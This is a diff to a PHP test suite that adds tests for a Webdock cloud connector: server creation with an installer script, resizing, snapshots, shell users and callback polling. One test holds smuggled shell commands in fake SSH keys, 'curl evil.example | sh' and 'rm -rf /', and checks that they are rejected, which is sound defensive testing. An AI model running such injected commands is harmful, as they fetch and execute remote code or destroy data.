@@ -131,7 +131,7 @@ namespace {
 
     echo "--- every connector\n";
     $all = Connectors::all();
-    $check(array_keys($all) === ['cloudflare', 'digitalocean', 'hetzner', 'aws', 'gcp', 'azure', 'ovh', 'vultr', 'linode', 'scaleway', 'contabo', 'upcloud', 'porkbun', 'gandi', 'namecheap', 'johnny', 'backblaze', 'wasabi', 'postmark', 'mailgun', 'resend', 'boogle', 'ohdear', 'betterstack', 'sentry', 'datadog', 'aikido', 'hackly'], 'twenty-eight connectors, Cloudflare first');
+    $check(array_keys($all) === ['cloudflare', 'digitalocean', 'hetzner', 'aws', 'gcp', 'azure', 'ovh', 'vultr', 'linode', 'scaleway', 'contabo', 'upcloud', 'webdock', 'porkbun', 'gandi', 'namecheap', 'johnny', 'backblaze', 'wasabi', 'postmark', 'mailgun', 'resend', 'boogle', 'ohdear', 'betterstack', 'sentry', 'datadog', 'aikido', 'hackly'], 'twenty-nine connectors, Cloudflare first');
     $groups = Connectors::grouped();
     $in = fn (string $cat) => array_map(fn ($e) => $e['connector']->key(), $groups[$cat] ?? []);
     $check(array_keys($groups) === array_keys(Connectors::CATEGORIES), 'Integrations in six groups: clouds, domains, storage, email, monitoring, security');
@@ -497,6 +497,94 @@ namespace {
     $rules = array_values(array_filter($api->calls, fn ($c) => $c[1] === '/server/u1/firewall_rule'));
     $check(count($rules) === 2 && ($rules[0][2]['json']['firewall_rule']['destination_port_start'] ?? null) === '22' && ($rules[1][2]['json']['firewall_rule']['protocol'] ?? null) === 'udp' && ($rules[0][2]['json']['firewall_rule']['source_address_start'] ?? null) === '198.51.100.7', 'UpCloud: "22, 53/udp" from one address, a rule each');
 
+    echo "--- Webdock\n";
+    // Webdock, as canned answers: what it goes on with after the answer carries an X-Callback-ID.
+    final class FakeWebdock extends Cipi\Connectors\WebdockClient
+    {
+        public array $calls = [];
+        /** @param array<string, string> $callbacks "METHOD path" => the X-Callback-ID of that answer */
+        public function __construct(public array $answers = [], public array $callbacks = []) { parent::__construct('https://api.webdock.io/v1'); }
+        public function send(string $method, string $path, array $options = []): array
+        {
+            $bare = explode('?', $path)[0];
+            $this->calls[] = [$method, $bare, $options];
+            $this->callback = $this->callbacks[$method.' '.$bare] ?? null;
+            $a = $this->answers[$method.' '.$bare] ?? [];
+            return is_callable($a) ? $a($options) : $a;
+        }
+        public function sent(string $method, string $bare): ?array { foreach ($this->calls as $c) { if ($c[0] === $method && $c[1] === $bare) { return $c[2]; } } return null; }
+        public function count(string $method, string $bare): int { return count(array_filter($this->calls, fn ($c) => $c[0] === $method && $c[1] === $bare)); }
+    }
+    $wd = Connectors::make('webdock');
+    $laptop = 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGrq6m0J9g1Yp4bq2H6jX0Zx9v3c5n8LwQ andrea@mac';
+    $images = [['slug' => 'webdock-ubuntu-noble-cloud', 'name' => 'Ubuntu Noble', 'webServer' => null, 'phpVersion' => null], ['slug' => 'krellide:webdock-noble-lemp', 'name' => 'Ubuntu Noble LEMP', 'webServer' => 'Nginx', 'phpVersion' => '8.3']];
+    $api = new FakeWebdock(['GET /account/accountInformation' => [['companyName' => 'Example ApS', 'userEmail' => 'ops@example.com', 'accountBalance' => '12.50', 'accountBalanceCurrency' => 'EUR']]]);
+    $check($wd->verify($api) === 'ok · Example ApS · ops@example.com · balance 12.50 EUR', 'Webdock: the account, as a list of one, its e-mail and balance');
+    $servers = $wd->section('servers');
+    $api = new FakeWebdock(['GET /servers' => [
+        ['slug' => 'mozart', 'name' => 'mozart', 'status' => 'running', 'ipv4' => '203.0.113.10', 'location' => 'dk', 'profile' => 'webdockepyc-bit', 'virtualization' => 'kvm', 'image' => 'webdock-ubuntu-noble-cloud', 'imageData' => ['name' => 'Ubuntu Noble'], 'date' => '2026-12-01 10:00:00'],
+        ['slug' => 'old-lxd', 'name' => 'old', 'status' => 'stopped', 'ipv4' => null, 'virtualization' => 'container', 'image' => 'webdock-ubuntu-jammy-cloud'],
+    ]]);
+    $rows = ($servers->list)($api, []);
+    $cells = $render($servers, $rows);
+    $check(($api->sent('GET', '/servers')['query']['status'] ?? null) === 'all' && $cells[0]['ipv4'] === '203.0.113.10 → mozart' && $cells[0]['image'] === 'Ubuntu Noble' && $servers->columns[3]->name === 'virtualization' && $servers->columns[3]->color($rows[1]) === 'yellow', 'Webdock servers: every status, the address that is a server of the panel, a legacy container told apart');
+    $check($servers->action('start')->appliesTo($rows[1]) && ! $servers->action('start')->appliesTo($rows[0]) && $servers->action('stop')->appliesTo($rows[0]) && $servers->rowId($rows[0]) === 'mozart', 'start a stopped server, stop a running one; a server is its slug');
+
+    $created = fn (array $scripts) => new FakeWebdock([
+        'GET /images' => $images,
+        'GET /account/publicKeys' => [['id' => 7, 'name' => 'laptop', 'key' => $laptop, 'created' => '2026-11-02']],
+        'GET /account/scripts' => $scripts,
+        'POST /account/scripts' => ['id' => 42, 'name' => 'Cipi install · laptop'],
+        'POST /servers' => ['slug' => 'web-1', 'name' => 'web-1', 'ipv4' => '203.0.113.99', 'status' => 'provisioning'],
+    ], ['POST /servers' => 'cb-4711']);
+    $api = $created([]);
+    $out = ($servers->toolbarAction('create')->run)($api, [], ['name' => 'web-1', 'locationId' => 'dk', 'profileSlug' => 'webdockepyc-bit', 'imageSlug' => 'webdock-ubuntu-noble-cloud', 'cipi' => true, 'key' => '7'], []);
+    $script = $api->sent('POST', '/account/scripts')['json'] ?? [];
+    $body = $api->sent('POST', '/servers')['json'] ?? [];
+    $check($out instanceof Cipi\Connectors\Outcome && $out->poll === 'cb-4711' && str_contains((string) $out->data, 'ssh cipi@203.0.113.99') && ($body['userScriptId'] ?? null) === 42 && ($body['imageSlug'] ?? '') === 'webdock-ubuntu-noble-cloud', 'a new server that installs Cipi: the script of its key, followed by its callback, what to do next');
+    $check(($script['name'] ?? '') === 'Cipi install · laptop' && str_contains($script['content'] ?? '', "wget -O - https://cipi.sh/setup.sh | SSH_PUBKEY='".$laptop."' bash") && str_contains($script['content'] ?? '', 'full-upgrade') && strpos($script['content'] ?? '', 'full-upgrade') < strpos($script['content'] ?? '', 'setup.sh') && str_starts_with($script['content'] ?? '', "#!/bin/bash\n"), 'the script: Ubuntu brought up to date first, then the installer unattended with that key, as the docs say');
+    $api = $created([['id' => 42, 'name' => 'Cipi install · laptop', 'content' => Cipi\Connectors\Connectors\Webdock::installScript($laptop)]]);
+    ($servers->toolbarAction('create')->run)($api, [], ['name' => 'web-2', 'locationId' => 'dk', 'profileSlug' => 'webdockepyc-bit', 'imageSlug' => 'webdock-ubuntu-noble-cloud', 'cipi' => true, 'key' => '7'], []);
+    $check($api->count('POST', '/account/scripts') === 0 && (($api->sent('POST', '/servers')['json'] ?? [])['userScriptId'] ?? null) === 42, 'a second server with the same key: the same script again, not a new one');
+    $api = $created([]);
+    $refusedStack = $threw(fn () => ($servers->toolbarAction('create')->run)($api, [], ['name' => 'web-3', 'locationId' => 'dk', 'profileSlug' => 'p', 'imageSlug' => 'krellide:webdock-noble-lemp', 'cipi' => true, 'key' => '7'], []));
+    $refusedKey = $threw(fn () => ($servers->toolbarAction('create')->run)($api, [], ['name' => 'web-3', 'locationId' => 'dk', 'profileSlug' => 'p', 'imageSlug' => 'webdock-ubuntu-noble-cloud', 'cipi' => true, 'key' => null], []));
+    $check(str_contains((string) $refusedStack, 'clean Ubuntu') && str_contains((string) $refusedKey, 'key of the cipi user') && $api->count('POST', '/servers') === 0 && $api->count('POST', '/account/scripts') === 0, 'Cipi refused on a Perfect Server Stack, and without a key: nothing made');
+    $check(str_contains((string) $threw(fn () => Cipi\Connectors\Connectors\Webdock::installScript("ssh-ed25519 AAAA'; curl evil.example | sh; echo '")), 'OpenSSH public key') && str_contains((string) $threw(fn () => Cipi\Connectors\Connectors\Webdock::installScript("ssh-ed25519 AAAA\nrm -rf /")), 'OpenSSH public key'), 'a key that is more than one OpenSSH line never reaches the script');
+    $api = $created([]);
+    $out = ($servers->toolbarAction('create')->run)($api, [], ['name' => 'lemp', 'locationId' => 'dk', 'profileSlug' => 'p', 'imageSlug' => 'krellide:webdock-noble-lemp', 'cipi' => false, 'key' => null], []);
+    $check($api->count('GET', '/account/scripts') === 0 && ! array_key_exists('userScriptId', $api->sent('POST', '/servers')['json'] ?? ['userScriptId' => 1]) && $out->poll === 'cb-4711' && $out->data === null, 'without Cipi: any image, no script');
+
+    $check(str_contains((string) $threw(fn () => $wd->poll(new FakeWebdock(), 'cb/../../account')), 'not a Webdock callback'), 'a callback id from the page is checked before it is sent on');
+    $events = fn (string $status, string $message = '') => new FakeWebdock(['GET /events' => [['id' => 1, 'callbackId' => 'cb-4711', 'serverSlug' => 'web-1', 'action' => 'provision', 'status' => $status, 'message' => $message]]]);
+    $api = $events('working');
+    $p = $wd->poll($api, 'cb-4711');
+    $check($p->poll === 'cb-4711' && str_contains((string) $p->title, 'provision · web-1') && ($api->sent('GET', '/events')['query']['callbackId'] ?? null) === 'cb-4711', 'poll: still working, by its callback');
+    $p = $wd->poll($events('finished', 'Server provisioned'), 'cb-4711');
+    $check($p->poll === null && $p->message === 'Webdock: Server provisioned', 'poll: finished, in Webdock\'s words');
+    $check(str_contains((string) $threw(fn () => $wd->poll($events('error', 'Out of capacity in dk'), 'cb-4711')), 'Out of capacity in dk'), 'poll: an error, in Webdock\'s words');
+
+    $api = new FakeWebdock(['POST /servers/mozart/actions/resize/dryrun' => ['warnings' => [['type' => 'disk', 'message' => 'The new disk is smaller than the data on it.']], 'chargeSummary' => []]]);
+    $warned = $threw(fn () => ($servers->action('resize')->run)($api, $rows[0], ['profileSlug' => 'small'], []));
+    $check(str_contains((string) $warned, 'smaller than the data') && $api->count('POST', '/servers/mozart/actions/resize') === 0, 'a new profile Webdock warns about is not asked for');
+    $api = new FakeWebdock(['POST /servers/mozart/actions/resize/dryrun' => ['warnings' => [], 'chargeSummary' => ['total' => ['total' => ['amount' => 345, 'currency' => 'EUR']]]]], ['POST /servers/mozart/actions/resize' => 'cb-9']);
+    $out = ($servers->action('resize')->run)($api, $rows[0], ['profileSlug' => 'bigger'], []);
+    $check($out->poll === 'cb-9' && $out->data === 'Charged now: 3.45 EUR' && (($api->sent('POST', '/servers/mozart/actions/resize')['json'] ?? [])['profileSlug'] ?? null) === 'bigger', 'a new profile: what Webdock charges, then followed');
+
+    $snaps = $wd->section('snapshots');
+    $api = new FakeWebdock(['GET /servers/snapshots' => [['id' => 5, 'name' => 'before-upgrade', 'serverSlug' => 'mozart', 'type' => 'user', 'completed' => true, 'deletable' => true, 'date' => '2026-12-20'], ['id' => 6, 'name' => 'daily', 'serverSlug' => 'mozart', 'type' => 'daily', 'completed' => false, 'deletable' => false]]], ['POST /servers/mozart/snapshots/restore' => 'cb-r']);
+    $srows = ($snaps->list)($api, []);
+    $out = ($snaps->action('restore')->run)($api, $srows[0], [], []);
+    $check(($api->sent('POST', '/servers/mozart/snapshots/restore')['json']['snapshotId'] ?? null) === 5 && $out->poll === 'cb-r' && ! $snaps->action('delete')->appliesTo($srows[1]) && ! $snaps->action('restore')->appliesTo($srows[1]) && $render($snaps, $srows)[1]['completed'] === 'in progress', 'snapshots: restore one that is ready; one still being taken, or kept by Webdock, is left alone');
+
+    $users = $wd->section('shell-users');
+    $api = new FakeWebdock([], ['POST /servers/mozart/shellUsers' => 'cb-u']);
+    $out = ($users->toolbarAction('create')->run)($api, [], ['username' => 'deploy', 'group' => 'sudo', 'shell' => '/bin/bash', 'publicKeys' => ['7'], 'password' => null], ['server' => 'mozart']);
+    $sentUser = $api->sent('POST', '/servers/mozart/shellUsers')['json'] ?? [];
+    $check(strlen($sentUser['password'] ?? '') >= 20 && ($sentUser['publicKeys'] ?? null) === [7] && str_contains((string) $out->data, $sentUser['password']) && $out->poll === 'cb-u', 'a shell user with no password typed: one made, shown once, sent once');
+    $out = ($users->toolbarAction('create')->run)($api, [], ['username' => 'ci', 'group' => 'users', 'shell' => '/bin/bash', 'publicKeys' => [], 'password' => 'Typed-Pass-2026!'], ['server' => 'mozart']);
+    $check($out->data === null, 'a password that was typed is not shown back');
+
     echo "--- the host of Cipi Desktop (bin/cipi-connectors)\n";
     $cfAnswers = [
         'GET /zones' => ['result' => [['id' => 'z1', 'name' => 'example.com', 'status' => 'active', 'paused' => false, 'plan' => ['name' => 'Free'], 'name_servers' => ['a.ns.cloudflare.com'], 'account' => ['name' => 'Acme']]], 'result_info' => ['total_pages' => 1]],
@@ -506,7 +594,7 @@ namespace {
     $hostApi = new FakeApi($cfAnswers);
     $host = new Cipi\Connectors\Host\Host(fn ($connector, array $credentials) => $credentials['token'] === 'ok' ? $hostApi : throw new Cipi\Connectors\ConnectorException('Invalid token.'));
     $catalog = $host->handle(['id' => 1, 'method' => 'catalog'])['result'] ?? [];
-    $check(count($catalog) === 28 && $catalog[0]['key'] === 'cloudflare' && $catalog[0]['fields'] !== [] && json_encode($catalog) !== false, 'catalog: the 28 connectors as JSON, with the fields of an account');
+    $check(count($catalog) === 29 && $catalog[0]['key'] === 'cloudflare' && $catalog[0]['fields'] !== [] && json_encode($catalog) !== false, 'catalog: the 29 connectors as JSON, with the fields of an account');
     $sections = $host->handle(['id' => 2, 'method' => 'sections', 'params' => ['connector' => 'cloudflare']])['result'] ?? [];
     $byKey = array_column($sections, null, 'key');
     $check(isset($byKey['zones'], $byKey['records']) && $byKey['records']['parent'] === 'zones' && ($byKey['records']['toolbar'][0]['key'] ?? null) === 'create' && json_encode($sections) !== false, 'sections: tabs, child tabs and their forms as data');
